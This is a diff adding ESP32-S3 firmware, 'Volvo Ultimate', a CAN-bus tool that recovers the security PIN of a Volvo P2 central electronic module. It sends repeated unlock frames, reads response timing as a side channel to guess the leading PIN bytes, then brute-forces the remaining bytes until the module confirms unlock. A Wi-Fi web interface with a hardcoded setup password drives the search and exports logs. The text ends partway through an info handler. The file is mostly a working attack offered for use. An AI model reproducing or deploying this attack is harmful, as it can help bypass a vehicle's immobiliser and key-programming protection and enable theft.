@@ -1,0 +1,1118 @@
+/*
+ * Volvo Ultimate - ESP32-S3
+ * HS-CAN tool for Volvo P2 CEM (S60 2007 / CEM-L, 500 kbit, extended id).
+ *
+ * GPIO17 = TWAI TX -> transceiver TXD
+ * GPIO18 = TWAI RX -> transceiver RXD
+ * Timing uses the longest recessive gap on RXD, same idea as the Teensy build.
+ */
+
+#include "types.h"
+#include <WiFi.h>
+#include <WebServer.h>
+#include <Preferences.h>
+#include <driver/twai.h>
+#include <soc/gpio_struct.h>
+#include <esp_heap_caps.h>
+
+#define CAN_TX_PIN GPIO_NUM_17
+#define CAN_RX_PIN GPIO_NUM_18
+#define CEM_HS_ID  0x50
+#define CAN_CMD_ID 0xFFFFE
+
+static const char* SETUP_SSID = "Volvo-Setup";
+static const char* SETUP_PASS = "setup1234";
+
+static const uint8_t SHUFFLES[4][6] = {
+  {0, 1, 2, 3, 4, 5},
+  {3, 1, 5, 0, 2, 4},
+  {5, 2, 1, 4, 0, 3},
+  {2, 4, 5, 0, 3, 1}
+};
+static const uint32_t FULL_RANGES[7]  = {100, 50, 25, 12, 6, 3, 2};
+static const uint32_t FULL_SAMPLES[7] = {10, 20, 50, 100, 200, 300, 400};
+
+Preferences prefs;
+WebServer server(80);
+
+String homeSSID, homePASS;
+bool wifiConfigured = false;
+
+volatile bool searching = false;
+volatile bool pauseSearch = false;
+volatile bool found = false;
+uint8_t pin[6] = {0};
+uint8_t wirePin[6] = {0};
+int knownBytes = 0;
+uint32_t attempts = 0;
+uint32_t startTime = 0;
+uint32_t frozenSec = 0;
+uint32_t txCount = 0;
+uint32_t rxCount = 0;
+int lastGap = 0;
+int lastRtt = 0;
+uint32_t replyMin = 50;
+uint32_t replyAvg = 100;
+uint32_t replyMax = 150;
+
+int algoMode = 1;
+int shuffleIdx = 1;
+int calcBytes = 3;
+int simpleSamples = 8;
+int sampleScale = 20;
+int logSize = 10000;
+int metric = 0;
+bool revealAll = false;
+volatile bool pinSavePending = false;
+String savedPin;
+
+char statusBuf[96] = "Idle";
+portMUX_TYPE statusMux = portMUX_INITIALIZER_UNLOCKED;
+
+struct LogEntry {
+  uint8_t pin[6];
+  uint16_t gap_us;
+  uint16_t rtt_us;
+  uint8_t ok;
+};
+LogEntry* logBuf = nullptr;
+int logIdx = 0;
+int logCount = 0;
+
+static uint8_t binToBcd(uint8_t v) { return ((v / 10) << 4) | (v % 10); }
+static uint8_t bcdToBin(uint8_t v) { return ((v >> 4) * 10) + (v & 0x0f); }
+
+static void setStatus(const char* s) {
+  portENTER_CRITICAL(&statusMux);
+  strncpy(statusBuf, s, sizeof(statusBuf) - 1);
+  statusBuf[sizeof(statusBuf) - 1] = 0;
+  portEXIT_CRITICAL(&statusMux);
+}
+
+static void copyStatus(char* out, size_t n) {
+  portENTER_CRITICAL(&statusMux);
+  strncpy(out, statusBuf, n - 1);
+  out[n - 1] = 0;
+  portEXIT_CRITICAL(&statusMux);
+}
+
+static void toWire(const uint8_t* logical, uint8_t* wire) {
+  memset(wire, 0, 6);
+  const uint8_t* sh = SHUFFLES[shuffleIdx & 3];
+  for (int i = 0; i < 6; i++) wire[sh[i]] = logical[i];
+}
+
+static String pinText() {
+  bool known[6] = {};
+  const uint8_t* sh = SHUFFLES[shuffleIdx & 3];
+  int n = (found || revealAll) ? 6 : knownBytes;
+  for (int i = 0; i < n && i < 6; i++) known[sh[i]] = true;
+  String s;
+  for (int i = 0; i < 6; i++) {
+    if (i) s += ' ';
+    if (known[i]) {
+      char b[3];
+      snprintf(b, sizeof(b), "%02X", wirePin[i]);
+      s += b;
+    } else {
+      s += "--";
+    }
+  }
+  return s;
+}
+
+static void addLog(const uint8_t* wire, uint32_t gap, uint32_t rtt, bool ok) {
+  if (!logBuf || logSize <= 0) return;
+  LogEntry& e = logBuf[logIdx];
+  memcpy(e.pin, wire, 6);
+  e.gap_us = gap > 65535 ? 65535 : gap;
+  e.rtt_us = rtt > 65535 ? 65535 : rtt;
+  e.ok = ok ? 1 : 0;
+  logIdx = (logIdx + 1) % logSize;
+  if (logCount < logSize) logCount++;
+}
+
+static bool allocLog(int size) {
+  if (size < 100) size = 100;
+  if (size > 10000) size = 10000;
+  LogEntry* p = (LogEntry*)ps_malloc(size * sizeof(LogEntry));
+  if (!p) p = (LogEntry*)malloc(size * sizeof(LogEntry));
+  if (!p) return false;
+  if (logBuf) free(logBuf);
+  logBuf = p;
+  logSize = size;
+  logIdx = 0;
+  logCount = 0;
+  return true;
+}
+
+static inline uint32_t cpuCycles() {
+  uint32_t c;
+  __asm__ __volatile__("rsr %0, ccount" : "=a"(c));
+  return c;
+}
+
+static uint32_t measureGapUs() {
+  const uint32_t hz = getCpuFrequencyMhz() * 1000000UL;
+  const uint32_t window = (hz / 1000UL) * 2UL;
+  const uint32_t mask = 1UL << CAN_RX_PIN;
+  uint32_t start = cpuCycles();
+  uint32_t limit = start + window;
+  uint32_t maxHigh = 0;
+  uint32_t edges = 0;
+  uint32_t runStart = start;
+  int last = -1;
+
+  portDISABLE_INTERRUPTS();
+  while ((int32_t)(limit - cpuCycles()) > 0) {
+    int level = (GPIO.in & mask) ? 1 : 0;
+    if (last < 0) {
+      last = level;
+      runStart = cpuCycles();
+      continue;
+    }
+    if (level == last) continue;
+    uint32_t now = cpuCycles();
+    edges++;
+    if (last == 1) {
+      uint32_t run = now - runStart;
+      if (run > maxHigh) maxHigh = run;
+    }
+    runStart = now;
+    last = level;
+  }
+  uint32_t tail = cpuCycles() - runStart;
+  if (last == 1 && tail > maxHigh) maxHigh = tail;
+  portENABLE_INTERRUPTS();
+
+  if (edges < 2) return 0;
+  return (uint32_t)((uint64_t)maxHigh * 1000000ULL / hz);
+}
+
+static bool initCAN() {
+  twai_general_config_t g = TWAI_GENERAL_CONFIG_DEFAULT(CAN_TX_PIN, CAN_RX_PIN, TWAI_MODE_NORMAL);
+  twai_timing_config_t t = TWAI_TIMING_CONFIG_500KBITS();
+  twai_filter_config_t f = TWAI_FILTER_CONFIG_ACCEPT_ALL();
+  if (twai_driver_install(&g, &t, &f) != ESP_OK) return false;
+  return twai_start() == ESP_OK;
+}
+
+static void drainRx() {
+  twai_message_t dump;
+  while (twai_receive(&dump, 0) == ESP_OK) {}
+}
+
+static bool sendRaw(const uint8_t data[8], Attempt* out, bool timed) {
+  twai_message_t m = {};
+  m.identifier = CAN_CMD_ID;
+  m.extd = 1;
+  m.data_length_code = 8;
+  memcpy(m.data, data, 8);
+
+  drainRx();
+  uint32_t t0 = micros();
+  if (twai_transmit(&m, pdMS_TO_TICKS(20)) != ESP_OK) return false;
+  txCount++;
+
+  uint32_t gap = timed ? measureGapUs() : 0;
+  Attempt local = {};
+  local.gap = gap;
+  uint32_t until = millis() + (timed ? 3 : 2);
+  while ((int32_t)(until - millis()) > 0) {
+    twai_message_t r;
+    if (twai_receive(&r, 0) != ESP_OK) continue;
+    rxCount++;
+    if ((r.identifier & 0xFFFF) != 0x0003) continue;
+    local.got = true;
+    local.id = r.identifier;
+    local.rtt = micros() - t0;
+    memcpy(local.reply, r.data, 8);
+    local.unlocked = (r.data[0] == CEM_HS_ID && r.data[1] == 0xB9 && r.data[2] == 0x00);
+    break;
+  }
+  lastGap = gap;
+  lastRtt = local.got ? (int)local.rtt : -1;
+  if (out) *out = local;
+  return true;
+}
+
+static void rememberPin() { pinSavePending = true; }
+
+static uint32_t sampleOf(const Attempt& a) {
+  if (metric == 1) return a.got ? a.rtt : 0;
+  return a.gap;
+}
+
+static bool sendUnlock(const uint8_t* logical, Attempt* out, bool timed, bool store) {
+  uint8_t data[8] = {CEM_HS_ID, 0xBE, 0, 0, 0, 0, 0, 0};
+  const uint8_t* sh = SHUFFLES[shuffleIdx & 3];
+  for (int i = 0; i < 6; i++) data[2 + sh[i]] = logical[i];
+  uint8_t wire[6];
+  memcpy(wire, data + 2, 6);
+  bool sent = sendRaw(data, out, timed);
+  if (!sent) return false;
+  attempts++;
+  bool ok = out && out->unlocked;
+  if (store || ok) addLog(wire, out ? out->gap : 0, (out && out->got) ? out->rtt : 0, ok);
+  if (ok) {
+    memcpy(wirePin, wire, 6);
+    memcpy(pin, logical, 6);
+    knownBytes = 6;
+    revealAll = true;
+    found = true;
+    searching = false;
+    setStatus("PIN verified");
+    rememberPin();
+  }
+  if ((attempts & 7) == 0) vTaskDelay(1);
+  return sent;
+}
+
+static void profileBaseline() {
+  setStatus("Profiling");
+  double g = 0, r = 0, g2 = 0, r2 = 0;
+  uint32_t n = 0;
+  uint8_t trial[6];
+  for (int i = 0; i < 200 && searching; i++) {
+    while (pauseSearch && searching) vTaskDelay(1);
+    for (int j = 0; j < 6; j++) trial[j] = binToBcd(random(0, 100));
+    Attempt a;
+    if (!sendUnlock(trial, &a, true, true)) continue;
+    g += a.gap;
+    g2 += (double)a.gap * a.gap;
+    if (a.got) {
+      r += a.rtt;
+      r2 += (double)a.rtt * a.rtt;
+    }
+    n++;
+  }
+  if (n == 0) n = 1;
+  double vg = g2 / n - (g / n) * (g / n);
+  double vr = r2 / n - (r / n) * (r / n);
+  metric = (vg < 9.0 && vr > vg) ? 1 : 0;
+  replyAvg = (uint32_t)((metric ? (r / n) : (g / n)));
+  if (replyAvg < 2) replyAvg = 2;
+  replyMin = replyAvg / 2;
+  if (replyMin < 1) replyMin = 1;
+  replyMax = replyAvg + replyAvg / 2;
+  if (replyMax < replyMin + 8) replyMax = replyMin + 8;
+  if (replyMax > replyMin + 1500) replyMax = replyMin + 1500;
+  char buf[96];
+  snprintf(buf, sizeof(buf), "Profile %s %lu us", metric ? "rtt" : "gap", (unsigned long)replyAvg);
+  setStatus(buf);
+}
+
+static void sortCand(Cand* a, uint32_t n) {
+  for (uint32_t i = 1; i < n; i++) {
+    Cand key = a[i];
+    int j = (int)i - 1;
+    while (j >= 0 && a[j].score < key.score) {
+      a[j + 1] = a[j];
+      j--;
+    }
+    a[j + 1] = key;
+  }
+}
+
+static bool searchRange(uint8_t* seq, uint32_t pos, uint32_t range, uint32_t samples) {
+  if (replyMax <= replyMin + 1) return false;
+  uint32_t span = replyMax - replyMin;
+  uint32_t* hist = (uint32_t*)malloc(span * sizeof(uint32_t));
+  if (!hist) {
+    setStatus("No RAM for histogram");
+    searching = false;
+    return true;
+  }
+  Cand seqOut[100];
+
+  for (uint32_t n = 0; n < range && searching; n++) {
+    while (pauseSearch && searching) vTaskDelay(1);
+    pin[pos] = seq[n];
+    memset(hist, 0, span * sizeof(uint32_t));
+    for (uint32_t pin2 = 0; pin2 < 100 && searching; pin2++) {
+      if (pos + 1 < 6) pin[pos + 1] = binToBcd(pin2);
+      for (uint32_t j = 0; j < samples && searching; j++) {
+        while (pauseSearch && searching) vTaskDelay(1);
+        if (pos + 2 < 6) {
+          pin[pos + 2] = (range < 100) ? (uint8_t)random(100, 256) : binToBcd(j % 100);
+        }
+        Attempt a;
+        if (!sendUnlock(pin, &a, true, true)) continue;
+        if (found) {
+          free(hist);
+          return true;
+        }
+        uint32_t idx = sampleOf(a);
+        if (idx < replyMin) idx = replyMin;
+        if (idx >= replyMax) idx = replyMax - 1;
+        hist[idx - replyMin]++;
+      }
+    }
+    if (pos + 1 < 6) pin[pos + 1] = 0;
+    if (pos + 2 < 6) pin[pos + 2] = 0;
+
+    uint32_t prod = 0;
+    for (uint32_t k = replyMin; k < replyMax; k++) prod += hist[k - replyMin] * k;
+    seqOut[n].value = pin[pos];
+    seqOut[n].score = prod;
+
+    toWire(pin, wirePin);
+    knownBytes = pos + 1;
+    char buf[96];
+    snprintf(buf, sizeof(buf), "Full byte %lu  %lu/%lu", (unsigned long)pos, (unsigned long)(n + 1), (unsigned long)range);
+    setStatus(buf);
+  }
+  free(hist);
+  if (!searching) return true;
+
+  sortCand(seqOut, range);
+  for (uint32_t i = 0; i < range; i++) seq[i] = seqOut[i].value;
+  if (range == 2) {
+    pin[pos] = seqOut[0].value;
+    toWire(pin, wirePin);
+    knownBytes = pos + 1;
+  }
+  return !searching;
+}
+
+static void runFull() {
+  memset(pin, 0, sizeof(pin));
+  knownBytes = 0;
+  found = false;
+  profileBaseline();
+  if (!searching) return;
+
+  int bytes = calcBytes;
+  if (bytes < 1) bytes = 1;
+  if (bytes > 4) bytes = 4;
+
+  for (int pos = 0; pos < bytes && searching; pos++) {
+    uint8_t seq[100];
+    for (int i = 0; i < 100; i++) seq[i] = binToBcd(i);
+    for (int step = 0; step < 7 && searching; step++) {
+      uint32_t samples = FULL_SAMPLES[step] * (uint32_t)sampleScale / 100;
+      if (samples < 1) samples = 1;
+      if (searchRange(seq, pos, FULL_RANGES[step], samples)) return;
+    }
+  }
+  if (!found && searching) {
+    toWire(pin, wirePin);
+    knownBytes = bytes;
+    setStatus("Prefix ready");
+  }
+}
+
+static void runSimple() {
+  memset(pin, 0, sizeof(pin));
+  knownBytes = 0;
+  found = false;
+  int bytes = calcBytes;
+  if (bytes < 1) bytes = 1;
+  if (bytes > 4) bytes = 4;
+  int samples = simpleSamples < 1 ? 1 : simpleSamples;
+
+  for (int pos = 0; pos < bytes && searching; pos++) {
+    uint8_t best = 0;
+    uint32_t bestAvg = 0;
+    for (int v = 0; v < 100 && searching; v++) {
+      while (pauseSearch && searching) vTaskDelay(1);
+      pin[pos] = binToBcd(v);
+      uint64_t sum = 0;
+      uint32_t n = 0;
+      for (int s = 0; s < samples && searching; s++) {
+        while (pauseSearch && searching) vTaskDelay(1);
+        if (pos + 1 < 6) pin[pos + 1] = binToBcd(random(0, 100));
+        Attempt a;
+        if (!sendUnlock(pin, &a, true, true)) continue;
+        if (found) return;
+        sum += sampleOf(a);
+        n++;
+        vTaskDelay(1);
+      }
+      if (pos + 1 < 6) pin[pos + 1] = 0;
+      uint32_t avg = n ? (uint32_t)(sum / n) : 0;
+      if (avg > bestAvg) {
+        bestAvg = avg;
+        best = pin[pos];
+      }
+      toWire(pin, wirePin);
+      knownBytes = pos + 1;
+      char buf[96];
+      snprintf(buf, sizeof(buf), "Simple byte %d  %d/99", pos, v);
+      setStatus(buf);
+    }
+    pin[pos] = best;
+    toWire(pin, wirePin);
+    knownBytes = pos + 1;
+  }
+  if (!found && searching) {
+    toWire(pin, wirePin);
+    knownBytes = bytes;
+    setStatus("Prefix ready");
+  }
+}
+
+static void bruteRest(int from) {
+  if (from < 2) {
+    setStatus("Set Bytes to 2, 3 or 4");
+    searching = false;
+    return;
+  }
+  if (from > 6) from = 6;
+  int left = 6 - from;
+  for (int j = from; j < 6; j++) pin[j] = 0;
+  if (left == 0) {
+    Attempt a;
+    sendUnlock(pin, &a, false, true);
+    if (!found) {
+      setStatus("Not verified");
+      searching = false;
+    }
+    return;
+  }
+  uint32_t total = 1;
+  for (int i = 0; i < left; i++) total *= 100;
+  uint32_t t0 = millis();
+  revealAll = true;
+  for (uint32_t n = 0; n < total && searching && !found; n++) {
+    while (pauseSearch && searching) vTaskDelay(1);
+    uint32_t v = n;
+    for (int j = from; j < 6; j++) {
+      pin[j] = binToBcd(v % 100);
+      v /= 100;
+    }
+    Attempt a;
+    sendUnlock(pin, &a, false, (n % 200) == 0);
+    if (found) return;
+    if ((n & 127) == 0) {
+      toWire(pin, wirePin);
+      knownBytes = 6;
+      uint32_t el = millis() - t0;
+      uint32_t done = n + 1;
+      uint32_t eta = (uint32_t)(((uint64_t)el / done) * (total - done) / 1000);
+      char buf[96];
+      snprintf(buf, sizeof(buf), "Check %lu%%  ETA %lus",
+               (unsigned long)(((uint64_t)done * 100) / total), (unsigned long)eta);
+      setStatus(buf);
+    }
+  }
+  if (!found && searching) {
+    setStatus("Not verified");
+    searching = false;
+  }
+}
+
+static void searchTask(void*) {
+  while (true) {
+    if (searching && !found) {
+      if (algoMode == 0) runSimple();
+      else runFull();
+      if (searching && !found) bruteRest(knownBytes);
+    } else {
+      vTaskDelay(pdMS_TO_TICKS(50));
+    }
+  }
+}
+
+static const char SETUP_HTML[] PROGMEM = R"rawliteral(
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Volvo Ultimate</title>
+<style>
+body{font-family:Arial;background:#111;color:#eee;padding:20px}
+.box{max-width:440px;margin:auto;background:#1a1a1a;padding:20px;border-radius:10px}
+input{width:100%;padding:10px;margin:8px 0;border:none;border-radius:5px;box-sizing:border-box}
+input[type=checkbox]{width:auto}
+button{width:100%;padding:12px;background:#4CAF50;color:#fff;border:none;border-radius:5px;font-size:16px;margin-top:6px}
+.nets{background:#222;padding:8px;border-radius:5px;max-height:160px;overflow:auto;margin:8px 0}
+.net{padding:6px;cursor:pointer;border-bottom:1px solid #333}
+label{display:block;margin:8px 0}
+a{color:#4CAF50}
+</style>
+</head>
+<body>
+<div class="box">
+<h2>WiFi</h2>
+<button type="button" onclick="scan()">Scan networks</button>
+<div class="nets" id="nets">Press Scan</div>
+<form action="/savewifi" method="POST">
+<input name="ssid" id="ssid" placeholder="SSID" required>
+<input name="pass" type="password" placeholder="Password">
+<label><input type="checkbox" name="remember" checked> Remember this network</label>
+<button type="submit">Connect</button>
+</form>
+<p><a href="/?main=1">Open interface without home WiFi</a></p>
+</div>
+<script>
+function scan(){
+  document.getElementById('nets').textContent='Scanning...';
+  fetch('/scan').then(r=>r.json()).then(nets=>{
+    const box=document.getElementById('nets');
+    box.innerHTML='';
+    if(!nets.length){box.textContent='No networks';return;}
+    nets.forEach(n=>{
+      const d=document.createElement('div');
+      d.className='net';
+      d.textContent=n.ssid+' ('+n.rssi+' dBm)';
+      d.onclick=()=>{document.getElementById('ssid').value=n.ssid;};
+      box.appendChild(d);
+    });
+  }).catch(()=>{document.getElementById('nets').textContent='Scan failed';});
+}
+</script>
+</body>
+</html>
+)rawliteral";
+
+static const char MAIN_HTML[] PROGMEM = R"rawliteral(
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Volvo Ultimate</title>
+<style>
+body{font-family:Arial;background:#111;color:#eee;margin:0;padding:16px}
+.container{max-width:720px;margin:auto;background:#1a1a1a;padding:16px;border-radius:10px}
+h1{color:#4CAF50;text-align:center;margin:8px 0}
+.status{background:#222;padding:12px;border-radius:6px}
+button{background:#4CAF50;color:#fff;border:none;padding:10px 14px;border-radius:5px;margin:4px;cursor:pointer}
+button.stop{background:#c62828}
+.pin{font-size:26px;color:#4CAF50;text-align:center;letter-spacing:2px;font-weight:bold}
+.info{color:#aaa;font-size:14px}
+label{display:inline-block;margin:6px 10px 6px 0}
+input,select{padding:6px;border-radius:4px;border:none}
+pre{white-space:pre-wrap;background:#0e0e0e;padding:10px;border-radius:6px;min-height:48px}
+a{color:#4CAF50}
+</style>
+</head>
+<body>
+<div class="container">
+<h1>Volvo Ultimate</h1>
+<div class="status">
+<div>Status: <b id="status">Idle</b></div>
+<div class="pin" id="pin">-- -- -- -- -- --</div>
+<div class="info">
+Attempts <span id="attempts">0</span> |
+Time <span id="time">0</span>s |
+Gap <span id="gap">-</span> us |
+RTT <span id="rtt">-</span> us<br>
+TX <span id="tx">0</span> | RX <span id="rx">0</span> |
+Avg gap <span id="avg">-</span> us<br>
+<span id="net"></span><br>
+<span id="saved"></span>
+</div>
+</div>
+<div style="text-align:center;margin-top:10px">
+<button onclick="go('/start')">Start</button>
+<button class="stop" onclick="go('/stop')">Stop</button>
+<button onclick="window.open('/export','_blank')">Export log</button>
+<button onclick="show('/info')">Info</button>
+<button onclick="show('/listen')">Listen</button>
+<button onclick="show('/speedscan')">Speed scan</button>
+<button onclick="show('/testframe')">Test request</button>
+</div>
+<div style="background:#222;padding:10px;border-radius:6px;margin-top:10px">
+<label>Algorithm
+<select id="algo" onchange="saveAlgo(this.value)">
+<option value="0">Simple</option>
+<option value="1">Full</option>
+</select>
+</label>
+<label>Bytes <input id="bytes" type="number" min="2" max="4" value="3" style="width:60px"></label>
+<label>Simple samples <input id="samples" type="number" min="1" max="50" value="8" style="width:60px"></label>
+<label>Full scale % <input id="scale" type="number" min="1" max="100" value="20" style="width:70px"></label>
+<label>Shuffle <input id="shuffle" type="number" min="0" max="3" value="1" style="width:50px"></label>
+<label>Log <input id="logsize" type="number" min="100" max="10000" value="2000" style="width:80px"></label>
+<button onclick="saveSettings()">Save settings</button>
+<p class="info">Full finds the first bytes from response timing, then checks every remaining combination until the CEM confirms. Bytes 3 is about 1 000 000 checks. Bytes 2 is about 100 000 000 and can take days. S60 2007 uses shuffle 1.</p>
+</div>
+<pre id="out"></pre>
+<p><a href="/?setup=1">WiFi setup</a></p>
+</div>
+<script>
+function go(u){fetch(u);}
+function show(u){
+  document.getElementById('out').textContent='...';
+  fetch(u).then(r=>r.text()).then(t=>{document.getElementById('out').textContent=t;});
+}
+function saveAlgo(v){fetch('/setalgo?mode='+v);}
+function saveSettings(){
+  const q=new URLSearchParams({
+    algo:document.getElementById('algo').value,
+    bytes:document.getElementById('bytes').value,
+    samples:document.getElementById('samples').value,
+    scale:document.getElementById('scale').value,
+    shuffle:document.getElementById('shuffle').value,
+    logsize:document.getElementById('logsize').value
+  });
+  fetch('/savesettings?'+q).then(r=>r.text()).then(t=>{document.getElementById('out').textContent=t;});
+}
+function update(){
+  fetch('/status').then(r=>r.json()).then(d=>{
+    document.getElementById('status').textContent=d.status;
+    document.getElementById('pin').textContent=d.pin;
+    document.getElementById('attempts').textContent=d.attempts;
+    document.getElementById('time').textContent=d.time;
+    document.getElementById('gap').textContent=d.gap;
+    document.getElementById('rtt').textContent=d.rtt;
+    document.getElementById('tx').textContent=d.tx;
+    document.getElementById('rx').textContent=d.rx;
+    document.getElementById('avg').textContent=d.avg;
+    document.getElementById('net').textContent=d.net;
+    document.getElementById('saved').textContent=d.saved ? ('Saved '+d.saved) : '';
+    if(document.activeElement.tagName!=='INPUT' && document.activeElement.tagName!=='SELECT'){
+      document.getElementById('algo').value=d.algo;
+      document.getElementById('bytes').value=d.bytes;
+      document.getElementById('samples').value=d.samples;
+      document.getElementById('scale').value=d.scale;
+      document.getElementById('shuffle').value=d.shuffle;
+      document.getElementById('logsize').value=d.logSize;
+    }
+  }).catch(()=>{});
+}
+setInterval(update,700);
+update();
+</script>
+</body>
+</html>
+)rawliteral";
+
+static String jsonEscape(const String& in) {
+  String o;
+  o.reserve(in.length() + 4);
+  for (unsigned i = 0; i < in.length(); i++) {
+    char c = in[i];
+    if (c == '"' || c == '\\') o += '\\';
+    if ((uint8_t)c >= 32) o += c;
+  }
+  return o;
+}
+
+static void handleRoot() {
+  if (server.hasArg("setup")) {
+    server.send_P(200, "text/html", SETUP_HTML);
+    return;
+  }
+  if (server.hasArg("main") || wifiConfigured || WiFi.status() == WL_CONNECTED) {
+    server.send_P(200, "text/html", MAIN_HTML);
+    return;
+  }
+  server.send_P(200, "text/html", SETUP_HTML);
+}
+
+static void handleScan() {
+  int n = WiFi.scanNetworks();
+  String json = "[";
+  int shown = 0;
+  for (int i = 0; i < n && shown < 15; i++) {
+    String ssid = WiFi.SSID(i);
+    if (!ssid.length()) continue;
+    if (shown) json += ',';
+    json += "{\"ssid\":\"" + jsonEscape(ssid) + "\",\"rssi\":" + String(WiFi.RSSI(i)) + "}";
+    shown++;
+  }
+  json += "]";
+  WiFi.scanDelete();
+  server.send(200, "application/json", json);
+}
+
+static void handleSaveWiFi() {
+  if (!server.hasArg("ssid")) {
+    server.send(400, "text/plain", "SSID required");
+    return;
+  }
+  homeSSID = server.arg("ssid");
+  homePASS = server.arg("pass");
+  bool remember = server.hasArg("remember");
+  prefs.begin("wifi", false);
+  if (remember) {
+    prefs.putString("ssid", homeSSID);
+    prefs.putString("pass", homePASS);
+    prefs.putBool("ok", true);
+    wifiConfigured = true;
+  } else {
+    prefs.putBool("ok", false);
+    wifiConfigured = false;
+  }
+  prefs.end();
+
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAP(SETUP_SSID, SETUP_PASS);
+  WiFi.disconnect(false);
+  WiFi.begin(homeSSID.c_str(), homePASS.c_str());
+  uint8_t t = 0;
+  while (WiFi.status() != WL_CONNECTED && t < 24) {
+    delay(250);
+    t++;
+  }
+  String page = "<body style='background:#111;color:#eee;font-family:Arial'>";
+  if (WiFi.status() == WL_CONNECTED) {
+    page += "<h2>Connected</h2><p>Home IP " + WiFi.localIP().toString() + "</p>";
+    page += "<p>This device AP is still " + WiFi.softAPIP().toString() + "</p>";
+  } else {
+    page += "<h2>Home network failed</h2><p>Interface stays on the setup AP at " + WiFi.softAPIP().toString() + "</p>";
+  }
+  if (!remember) page += "<p>Network was not saved.</p>";
+  page += "<p><a style='color:#4CAF50' href='/?main=1'>Open interface</a></p></body>";
+  server.send(200, "text/html", page);
+}
+
+static void handleStatus() {
+  char st[96];
+  copyStatus(st, sizeof(st));
+  if (searching && startTime) frozenSec = (millis() - startTime) / 1000;
+  uint32_t sec = frozenSec;
+  String net = "AP " + WiFi.softAPIP().toString();
+  if (WiFi.status() == WL_CONNECTED) net += "  STA " + WiFi.localIP().toString();
+
+  String s = "{";
+  s += "\"status\":\"" + jsonEscape(String(st)) + "\",";
+  s += "\"pin\":\"" + pinText() + "\",";
+  s += "\"attempts\":" + String(attempts) + ",";
+  s += "\"time\":" + String(sec) + ",";
+  s += "\"gap\":" + String(lastGap) + ",";
+  s += "\"rtt\":" + String(lastRtt) + ",";
+  s += "\"tx\":" + String(txCount) + ",";
+  s += "\"rx\":" + String(rxCount) + ",";
+  s += "\"avg\":" + String(replyAvg) + ",";
+  s += "\"algo\":" + String(algoMode) + ",";
+  s += "\"bytes\":" + String(calcBytes) + ",";
+  s += "\"samples\":" + String(simpleSamples) + ",";
+  s += "\"scale\":" + String(sampleScale) + ",";
+  s += "\"shuffle\":" + String(shuffleIdx) + ",";
+  s += "\"logSize\":" + String(logSize) + ",";
+  s += "\"saved\":\"" + jsonEscape(savedPin) + "\",";
+  s += "\"net\":\"" + jsonEscape(net) + "\"";
+  s += "}";
+  server.send(200, "application/json", s);
+}
+
+static void handleSetAlgo() {
+  if (server.hasArg("mode")) {
+    algoMode = server.arg("mode").toInt() ? 1 : 0;
+    prefs.begin("cfg", false);
+    prefs.putInt("alg2", algoMode);
+    prefs.end();
+  }
+  server.send(200, "text/plain", "OK");
+}
+
+static void handleStart() {
+  if (!searching) {
+    searching = true;
+    found = false;
+    attempts = 0;
+    knownBytes = 0;
+    revealAll = false;
+    startTime = millis();
+    frozenSec = 0;
+    logIdx = 0;
+    logCount = 0;
+    memset(pin, 0, sizeof(pin));
+    memset(wirePin, 0, sizeof(wirePin));
+    setStatus("Searching");
+  }
+  server.send(200, "text/plain", "OK");
+}
+
+static void handleStop() {
+  searching = false;
+  setStatus("Stopped");
+  server.send(200, "text/plain", "OK");
+}
+
+static void handleExport() {
+  if (!logBuf || logCount == 0) {
+    server.send(200, "text/plain", "No log data");
+    return;
+  }
+  bool was = pauseSearch;
+  pauseSearch = true;
+  delay(30);
+  server.sendHeader("Content-Disposition", "attachment; filename=volvo_search.csv");
+  server.setContentLength(CONTENT_LENGTH_UNKNOWN);
+  server.send(200, "text/csv", "");
+  server.sendContent("pin,gap_us,rtt_us,verified\n");
+  int start = (logCount < logSize) ? 0 : logIdx;
+  int count = logCount;
+  char line[64];
+  for (int i = 0; i < count; i++) {
+    LogEntry& e = logBuf[(start + i) % logSize];
+    snprintf(line, sizeof(line), "%02X%02X%02X%02X%02X%02X,%u,%u,%u\n",
+             e.pin[0], e.pin[1], e.pin[2], e.pin[3], e.pin[4], e.pin[5],
+             e.gap_us, e.rtt_us, e.ok);
+    server.sendContent(line);
+  }
+  server.sendContent("");
+  pauseSearch = was;
+}
+
+static void holdBus() {
+  pauseSearch = true;
+  delay(20);
+}
+
+static void releaseBus() { pauseSearch = false; }
+
+static String hexFrame(const twai_message_t& r) {
+  String s = String(r.identifier, HEX);
+  s += r.extd ? " X " : " S ";
+  for (int i = 0; i < r.data_length_code; i++) {
+    if (r.data[i] < 16) s += "0";
+    s += String(r.data[i], HEX);
+  }
+  return s;
+}
+
+static void handleInfo() {
+  holdBus();
+  String result = "CEM info\n";
+  uint8_t req[8] = {0xCB, CEM_HS_ID, 0xB9, 0xF0, 0, 0, 0, 0};
+  Attempt a;
+  if (!sendRaw(req, &a, true)) {
+    result += "TX failed\n";
+    releaseBus();
+    server.send(200, "text/plain", result);
+    return;
+  }
+  uint32_t pn = 0;
+  int frame = 0;
+  uint32_t until = millis() + 400;
+  int seen = 0;
+  if (a.got) {
+    result += "first: " + String(a.id, HEX) + " ";
+    for (int i = 0; i < 8; i++) {
+      if (a.reply[i] < 16) result += "0";
+      result += String(a.reply[i], HEX);
+    }
+    result += "\n";
+    if (a.reply[0] & 0x80) {
+      pn = bcdToBin(a.reply[5]);
+      pn = pn * 100 + bcdToBin(a.reply[6]);
+      pn = pn * 100 + bcdToBin(a.reply[7]);
+      frame = 1;
+    }
+  }
+  while ((int32_t)(until - millis()) > 0 && seen < 8) {
+    twai_message_t r;
+    if (twai_receive(&r, pdMS_TO_TICKS(40)) != ESP_OK) continue;
+    if ((r.identifier & 0xFFFF) != 3 && (r.identifier & 0xFFFF) != 5) continue;
+    seen++;
+    result += hexFrame(r) + "\n";
+    if (frame == 0 && (r.data[0] & 0x80)) {
+      pn = bcdToBin(r.data[5]);
+      pn = pn * 100 + bcdToBin(r.data[6]);
+      pn = pn * 100 + bcdToBin(r.data[7]);
+      frame = 1;
+    } else if (frame == 1 && !(r.data[0] & 0x40)) {
+      pn = pn * 100 + bcdToBin(r.data[1]);
+      frame = 2;
+    }
+  }
+  if (frame == 2) result += "Part: " + String(pn) + "\n";
+  else result += "Part not decoded. Frames above are raw.\n";
+  result += "TX " + String(txCount) + " RX " + String(rxCount) + "\n";
+  releaseBus();
